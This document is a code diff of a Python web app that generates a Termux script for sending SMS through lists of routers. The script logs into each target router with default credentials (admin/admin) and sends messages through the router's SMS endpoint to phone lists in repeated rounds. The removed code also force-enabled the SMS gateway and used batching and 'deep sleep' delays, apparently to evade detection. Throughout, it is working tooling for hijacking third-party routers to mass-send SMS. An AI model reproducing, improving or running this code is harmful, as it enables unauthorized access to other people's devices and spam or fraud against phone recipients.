+    rounds = max(1, int(data.get("rounds", 10)))
+    delay_between_routers = max(1, int(data.get("delay_between_routers", 5)))
+    delay_between_rounds = max(1, int(data.get("delay_between_rounds", 10)))
     selected_targets = data.get("selected_targets", None)
 
     t = threading.Thread(
-        target=run_job,
-        args=(phones, messages_per_ip, workers, 10, 20, phones_per_batch, 
-              batch_delay_min, batch_delay_max, deep_sleep_after, 
-              deep_sleep_min, deep_sleep_max, distribute_phones, selected_targets),
+        target=run_round_robin_job,
+        args=(rounds, delay_between_routers, delay_between_rounds, selected_targets),
         daemon=True
     )
     t.start()
@@ -1202,15 +963,6 @@ def api_status():
     disk = load_json(JOB_STATUS_FILE, {})
     status = {**current_job, **{k: disk.get(k, current_job.get(k)) for k in current_job}}
     status["success"] = load_success_count()
-    status["phones_count"] = len(load_lines(PHONES_FILE))
-    status["texts_count"] = len(load_lines(TEXTS_FILE))
-    already = load_checked()
-    all_t = load_lines(TARGETS_FILE)
-    remaining = [t for t in all_t if normalize_target(t) not in already]
-    if not status.get("running"):
-        status["total"] = len(remaining)
-        status["done"] = len(already)
-        status["mode"] = "text" if load_lines(TEXTS_FILE) else "number"
     return jsonify(status)
 
 @app.route("/api/download-success")
@@ -1223,24 +975,15 @@ def api_download_success():
 def api_termux_script():
     phones = load_lines(PHONES_FILE) or ["+972500000000"]
     texts = load_lines(TEXTS_FILE)
-    msg_per = current_job.get("messages_per_ip", 1)
-    workers = current_job.get("workers", 1)
-    dmin = 10
-    dmax = 20
-    ppb = current_job.get("phones_per_batch", 4)
-    bdmin = current_job.get("batch_delay_min", 30)
-    bdmax = current_job.get("batch_delay_max", 45)
-    ds_after = current_job.get("deep_sleep_after", 5)
-    ds_min = current_job.get("deep_sleep_min", 180)
-    ds_max = current_job.get("deep_sleep_max", 240)
-    dist = current_job.get("distribute_phones", True)
+    rounds = current_job.get("rounds", 10)
+    dbr = current_job.get("delay_between_routers", 5)
+    dbrnd = current_job.get("delay_between_rounds", 10)
 
     script = f'''#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# As3ad Router SMS Tester - Termux Version (Marathon + Load Balancing)
+# As3ad Admin - Termux Standalone Script (Sequential Round-Robin)
 
-import os, sys, time, random, math
-from concurrent.futures import ThreadPoolExecutor, as_completed
+import os, sys, time, random, html, urllib.parse
 
 try:
     import requests, urllib3
@@ -1251,25 +994,15 @@ except ImportError:
 
 PHONES = {json.dumps(phones, ensure_ascii=False)}
 TEXTS = {json.dumps(texts, ensure_ascii=False)}
-MSG_PER_IP = {msg_per}
-WORKERS = {workers}
-DELAY_MIN = {dmin}
-DELAY_MAX = {dmax}
-PHONES_PER_BATCH = {ppb}
-BATCH_DELAY_MIN = {bdmin}
-BATCH_DELAY_MAX = {bdmax}
-DEEP_SLEEP_AFTER = {ds_after}
-DEEP_SLEEP_MIN = {ds_min}
-DEEP_SLEEP_MAX = {ds_max}
-DISTRIBUTE = {dist}
+ROUNDS = {rounds}
+DELAY_BETWEEN_ROUTERS = {dbr}
+DELAY_BETWEEN_ROUNDS = {dbrnd}
 
 ROUTER_USER = "admin"
 ROUTER_PASS = "admin"
 SMS_USER = "smsuser"
 SMS_PASS = "123456"
 TARGETS_FILE = "targets.txt"
-CHECKED_FILE = "sms_checked.txt"
-SUCCESS_FILE = "sms_success.txt"
 
 def normalize(t):
     t = t.strip()
@@ -1283,20 +1016,6 @@ def load_lines(path):
     if not os.path.exists(path): return []
     with open(path, "r", encoding="utf-8", errors="ignore") as f:
         return [l.strip() for l in f if l.strip() and not l.startswith("#")]
-
-def append(path, line):
-    with open(path, "a", encoding="utf-8") as f:
-        f.write(line + "\\n"); f.flush()
-        try: os.fsync(f.fileno())
-        except: pass
-
-def load_checked():
-    s = set()
-    for l in load_lines(CHECKED_FILE):
-        k = l.split("|")[0].strip()
-        n = normalize(k)
-        if n: s.add(n)
-    return s
 
 def login(session, host, port):
     for proto in ("https", "http"):
@@ -1315,129 +1034,69 @@ def login(session, host, port):
         except: continue
     return None, None
 
-def enable_gw(session, proto, host, port, stok):
-    base = f"{{proto}}://{{host}}:{{port}}"
-    url = f"{{base}}/cgi-bin/luci/;stok={{stok}}/admin/services/sms/smsgateway"
-    try: session.get(url + "/", timeout=45, verify=False)
-    except: pass
-    try:
-        files = {{
-            "cbi.submit": (None, "1"), "cbi.cbe.sms.gateway.enabled": (None, "1"),
-            "cbid.sms.gateway.enabled": (None, "1"), "cbid.sms.gateway.username": (None, SMS_USER),
-            "cbid.sms.gateway.password": (None, SMS_PASS), "cbi.apply": (None, "Save & Apply")
-        }}
-        r = session.post(url, files=files, timeout=45, verify=False)
-        if r.status_code == 200: return True
-    except: pass
-    return False
-
 def send_sms(session, proto, host, port, phone, text):
     url = f"{{proto}}://{{host}}:{{port}}/cgi-bin/sms_send"
+    clean_text = html.unescape(text)
+    encoded_text = urllib.parse.quote(clean_text)
+    full_url = f"{{url}}?username={{SMS_USER}}&password={{SMS_PASS}}&number={{phone}}&text={{encoded_text}}"
     try:
-        r = session.get(url, params={{"username": SMS_USER, "password": SMS_PASS, "number": phone, "text": text}}, timeout=45, verify=False)
+        r = session.get(full_url, timeout=45, verify=False)
         return r.status_code == 200, (r.text or "")[:120]
     except Exception as e:
         return False, str(e)[:120]
 
-def check_alive(session, proto, host, port):
-    try:
-        r = session.get(f"{{proto}}://{{host}}:{{port}}/cgi-bin/luci", timeout=15, verify=False)
-        return r.status_code == 200
-    except: return False
-
-def process(target, seq_num, assigned_phones):
-    full = normalize(target)
-    if not full: return full, False, "INVALID"
-    if not assigned_phones: return full, True, "NO PHONES"
-    
-    host, port = full.split(":")
-    s = requests.Session(); s.verify = False
-    proto, stok = login(s, host, port)
-    if not stok: return full, False, "LOGIN FAIL"
-    if not enable_gw(s, proto, host, port, stok): return full, False, "GATEWAY FAIL"
-    time.sleep(5)
-
-    mode = "text" if TEXTS else "number"
-    round_texts = []
-    for i in range(MSG_PER_IP):
-        if TEXTS:
-            base = random.choice(TEXTS)
-            round_texts.append(f"{{base}} ({{i+1}})" if MSG_PER_IP > 1 else base)
-        else:
-            round_texts.append(str(seq_num) if MSG_PER_IP == 1 else f"{{seq_num}}-{{i+1}}")
-
-    batches = [assigned_phones[i:i+PHONES_PER_BATCH] for i in range(0, len(assigned_phones), PHONES_PER_BATCH)]
-
-    ok_c = 0
-    total = 0
-    for i, text in enumerate(round_texts):
-        for batch_idx, batch in enumerate(batches):
-            batch_ok = 0
-            for phone in batch:
-                total += 1
-                ok, err = send_sms(s, proto, host, port, phone, text)
-                if not ok and ("timed out" in err or "Timeout" in err or "Connection" in err):
-                    print(f"  #{{seq_num}} {{full}} Timeout! Cooling down for 2 mins...")
-                    time.sleep(120)
-                    if not check_alive(s, proto, host, port): time.sleep(60)
-                if ok:
-                    ok_c += 1; batch_ok += 1
-                time.sleep(5)
-            
-            print(f"  #{{seq_num}} {{full}} | Batch {{batch_idx+1}}/{{len(batches)}} -> {{batch_ok}}/{{len(batch)}} OK")
-            
-            if batch_idx < len(batches) - 1:
-                time.sleep(random.uniform(BATCH_DELAY_MIN, BATCH_DELAY_MAX))
-            
-            if DEEP_SLEEP_AFTER > 0 and (batch_idx + 1) % DEEP_SLEEP_AFTER == 0 and batch_idx < len(batches) - 1:
-                print(f"  #{{seq_num}} Deep Sleep for {{DEEP_SLEEP_MIN}}s...")
-                time.sleep(random.uniform(DEEP_SLEEP_MIN, DEEP_SLEEP_MAX))
-
-    if ok_c > 0: return full, True, f"SENT {{ok_c}}/{{total}} (id={{seq_num}})"
-    return full, False, "SMS FAIL"
-
 def main():
-    if not os.path.exists(TARGETS_FILE):
+    targets = load_lines(TARGETS_FILE)
+    if not targets:
         print("Please create targets.txt first")
         return
-    all_t = load_lines(TARGETS_FILE)
-    seq_map = {{}}
-    for i, t in enumerate(all_t):
-        key = normalize(t)
-        if key: seq_map[key] = i + 1
-    done = load_checked()
-    rem = [t for t in all_t if normalize(t) not in done]
     
-    if not rem:
-        print("Nothing to do.")
-        return
-        
-    target_phones_map = {{}}
-    if DISTRIBUTE and len(rem) > 0:
-        chunk_size = math.ceil(len(PHONES) / len(rem))
-        for idx, t in enumerate(rem):
-            target_phones_map[t] = PHONES[idx*chunk_size : (idx+1)*chunk_size]
-    else:
-        for t in rem:
-            target_phones_map[t] = PHONES
+    router_sessions = {{}}
+    for t in targets:
+        full = normalize(t)
+        host, port = full.split(":")
+        s = requests.Session(); s.verify = False
+        proto, stok = login(s, host, port)
+        if stok:
+            router_sessions[t] = {{"session": s, "protocol": proto, "host": host, "port": port, "alive": True}}
+        else:
+            router_sessions[t] = {{"alive": False}}
+            print(f"[-] Failed to login: {{t}}")
 
-    mode = "TEXT ({{}} texts)".format(len(TEXTS)) if TEXTS else "NUMBER"
-    print(f"Total: {{len(all_t)}} | Done: {{len(done)}} | Remaining: {{len(rem)}}")
-    print(f"Phones: {{len(PHONES)}} | Per batch: {{PHONES_PER_BATCH}} | Mode: {{mode}} | Load Balance: {{DISTRIBUTE}}")
-    
-    succ = 0
-    with ThreadPoolExecutor(max_workers=WORKERS) as ex:
-        futs = {{ex.submit(process, t, seq_map.get(normalize(t), 0), target_phones_map[t]): t for t in rem}}
-        for fut in as_completed(futs):
-            t, ok, msg = fut.result()
-            append(CHECKED_FILE, t)
-            if ok:
-                succ += 1
-                append(SUCCESS_FILE, f"{{t}} | {{msg}}")
-                print(f"[+] {{t}} | {{msg}}")
-            else:
-                print(f"[-] {{t}} | {{msg}}")
-    print(f"\\nFinished | Success: {{succ}}")
+    phone_idx = 0
+    print(f"Starting {{ROUNDS}} rounds across {{len(targets)}} routers...")
+
+    for rnd in range(1, ROUNDS + 1):
+        print(f"--- Round {{rnd}}/{{ROUNDS}} ---")
+        for i, t in enumerate(targets):
+            rd = router_sessions[t]
+            if not rd["alive"]: continue
+            
+            phone = PHONES[phone_idx % len(PHONES)]
+            phone_idx += 1
+            
+            text = random.choice(TEXTS) if TEXTS else f"{{i+1}}-{{rnd}}"
+            
+            ok, err = send_sms(rd["session"], rd["protocol"], rd["host"], rd["port"], phone, text)
+            
+            if not ok:
+                proto, stok = login(rd["session"], rd["host"], rd["port"])
+                if stok:
+                    rd["protocol"] = proto
+                    ok, err = send_sms(rd["session"], rd["protocol"], rd["host"], rd["port"], phone, text)
+                if not ok:
+                    rd["alive"] = False
+            
+            status = "OK" if ok else "FAIL"
+            print(f"  [{{status}}] {{t}} -> {{phone}} | {{text}}")
+            
+            if i < len(targets) - 1:
+                time.sleep(DELAY_BETWEEN_ROUTERS)
+                
+        if rnd < ROUNDS:
+            time.sleep(DELAY_BETWEEN_ROUNDS)
+
+    print("\\nFinished.")
 
 if __name__ == "__main__":
     main()
